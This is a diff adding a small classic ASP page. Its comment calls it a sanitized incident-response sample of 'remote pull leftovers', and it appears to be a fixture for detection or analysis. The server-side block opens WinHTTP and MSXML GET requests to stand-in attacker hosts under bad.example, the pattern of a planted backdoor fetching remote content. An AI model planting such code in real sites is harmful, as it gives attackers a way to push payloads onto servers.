@@ -1,0 +1,11 @@
+<!DOCTYPE html>
+<html><body>
+<%
+' Sanitized classic ASP IR: WinHTTP / MSXML remote pull leftovers
+Set http = CreateObject("WinHttp.WinHttpRequest.5.1")
+http.Open "GET", "https://asp-winhttp.bad.example/w", False
+Set xmlhttp = CreateObject("MSXML2.ServerXMLHTTP")
+xmlhttp.Open "GET", "https://asp-msxml.bad.example/m", False
+xmlhttp.setRequestHeader "User-Agent", "x"
+%>
+</body></html>
